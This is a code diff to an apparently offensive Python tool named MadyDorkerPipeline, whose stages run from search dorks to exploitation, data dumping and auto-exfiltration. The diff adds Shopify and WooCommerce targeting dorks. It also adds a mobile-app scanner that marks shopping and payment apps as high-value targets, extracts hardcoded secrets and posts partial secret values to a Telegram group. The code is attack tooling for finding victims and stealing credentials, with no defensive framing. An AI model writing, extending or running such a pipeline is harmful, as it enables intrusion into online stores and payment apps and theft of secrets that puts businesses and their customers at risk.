@@ -63,6 +63,25 @@ from exfil_http import HTTPExfiltrator
 from exfil_oob import WebhookExfiltrator, BlindExfiltrator
 from exfil_crypto import ExfilCrypto, ExfilObfuscation
 
+# Phase 7f: Mobile app scanning
+try:
+    from mobile_app_scanner import MobileAppScanner, AndroidAPKScanner
+except ImportError:
+    MobileAppScanner = None
+    AndroidAPKScanner = None
+
+# Phase 7f: E-commerce targeting dorks
+try:
+    from ecommerce_targeting_dorks import (
+        ECOMMERCE_TARGETING_MAP,
+        ALL_ECOMMERCE_DORKS,
+        SHOPIFY_STORE_DORKS,
+        WOOCOMMERCE_STORE_DORKS
+    )
+except ImportError:
+    ECOMMERCE_TARGETING_MAP = {}
+    ALL_ECOMMERCE_DORKS = []
+
 
 class MadyDorkerPipeline:
     """Main v7.1 pipeline: Generate → Search → Detect → Exploit → Dump → Report.
@@ -136,6 +155,10 @@ class MadyDorkerPipeline:
         self._exfil_enabled = True  # Enable auto-exfiltration
         self._exfil_endpoint = None  # Will be set via Telegram
         
+        # Phase 7f: Mobile app scanner
+        self.mobile_scanner = MobileAppScanner() if MobileAppScanner else None
+        self._mobile_apps_to_scan = []  # Queue of APK/IPA paths
+        
         # Pipeline state
         self.running = False
         self.paused = False
@@ -145,6 +168,8 @@ class MadyDorkerPipeline:
             "vulns_found": 0,
             "dumps_extracted": 0,
             "errors": 0,
+            "mobile_apps_scanned": 0,
+            "high_value_apps_found": 0,
         }
     
     async def start(self):
@@ -925,6 +950,104 @@ class MadyDorkerPipeline:
         
         except Exception as e:
             self.logger.debug(f"[Phase 7e] Auto-exfil error: {e}")
+    
+    # ═════════════ PHASE 7f: AUTONOMOUS MOBILE APP SCANNING ═════════════
+    
+    async def _auto_mobile_app_scanning(self):
+        """Autonomously scan discovered mobile apps (APK/IPA files).
+        
+        Phase 7f: Extends bot to discover and analyze:
+        - Hardcoded API keys in mobile apps
+        - Payment app vulnerabilities
+        - Shopping app data extraction
+        - Mobile-specific API endpoints
+        """
+        if not self.mobile_scanner or not self._mobile_apps_to_scan:
+            return
+        
+        try:
+            # Process queued apps
+            for app_path in self._mobile_apps_to_scan[:5]:  # Process up to 5 per cycle
+                try:
+                    self.logger.info(f"[Phase 7f] Scanning mobile app: {app_path}")
+                    self.stats["mobile_apps_scanned"] += 1
+                    
+                    # Analyze APK/IPA
+                    if app_path.endswith('.apk'):
+                        analysis = await self.mobile_scanner.scan_apk_file(app_path)
+                    elif app_path.endswith('.ipa'):
+                        analysis = await self.mobile_scanner.scan_ipa_file(app_path)
+                    else:
+                        continue
+                    
+                    if not analysis:
+                        continue
+                    
+                    # Check if high-value target
+                    if analysis.is_shopping_app or analysis.is_payment_app:
+                        self.stats["high_value_apps_found"] += 1
+                        
+                        self.logger.info(f"[Phase 7f] HIGH-VALUE APP: {analysis.app_name} "
+                                       f"(Risk: {analysis.risk_score:.0f}%, Secrets: {len(analysis.secrets_found)})")
+                        
+                        # Store finding
+                        self.db.add_finding({
+                            "type": "mobile_app_scan",
+                            "target": analysis.package_name,
+                            "category": "MOBILE_SECURITY",
+                            "severity": "high" if analysis.risk_score >= 60 else "medium",
+                            "description": f"Mobile app analysis: {analysis.app_name} v{analysis.version}",
+                            "app_type": "shopping" if analysis.is_shopping_app else ("payment" if analysis.is_payment_app else "other"),
+                            "risk_score": analysis.risk_score,
+                            "secrets_found": len(analysis.secrets_found),
+                            "exploitable": analysis.exploitable,
+                            "payload": analysis.to_dict(),
+                            "timestamp": datetime.now().isoformat(),
+                            "auto_detected": True
+                        })
+                        
+                        # Alert to group
+                        if hasattr(self, '_report_chat_id') and self._report_chat_id:
+                            try:
+                                emoji = "🛒" if analysis.is_shopping_app else ("💳" if analysis.is_payment_app else "📱")
+                                
+                                message = (
+                                    f"{emoji} <b>MOBILE APP VULNERABILITY</b>\n\n"
+                                    f"<b>App:</b> {analysis.app_name}\n"
+                                    f"<b>Package:</b> <code>{analysis.package_name[:50]}</code>\n"
+                                    f"<b>Type:</b> {'Shopping' if analysis.is_shopping_app else 'Payment' if analysis.is_payment_app else 'Other'}\n"
+                                    f"<b>Version:</b> {analysis.version}\n"
+                                    f"<b>Risk Score:</b> <b>{analysis.risk_score:.0f}%</b>\n"
+                                    f"<b>Secrets Found:</b> {len(analysis.secrets_found)}\n"
+                                    f"<b>Exploitable:</b> {'✅ YES' if analysis.exploitable else '❌ NO'}"
+                                )
+                                
+                                if analysis.secrets_found:
+                                    message += f"\n\n<b>Top Secrets:</b>\n"
+                                    for secret in analysis.secrets_found[:3]:
+                                        message += f"• {secret.secret_type}: <code>{secret.value[:20]}...</code>\n"
+                                
+                                await self._send_to_report_group_safe(message)
+                            except:
+                                pass
+                    
+                except Exception as e:
+                    self.logger.error(f"[Phase 7f] Error analyzing {app_path}: {e}")
+            
+            # Clear processed apps
+            self._mobile_apps_to_scan = self._mobile_apps_to_scan[5:]
+        
+        except Exception as e:
+            self.logger.error(f"[Phase 7f] Mobile scanning error: {e}")
+    
+    def add_mobile_app_to_queue(self, app_path: str):
+        """Queue a mobile app for scanning.
+        
+        Args:
+            app_path: Path to APK or IPA file
+        """
+        if app_path not in self._mobile_apps_to_scan:
+            self._mobile_apps_to_scan.append(app_path)
     
     def pause(self):
         """Pause the pipeline."""
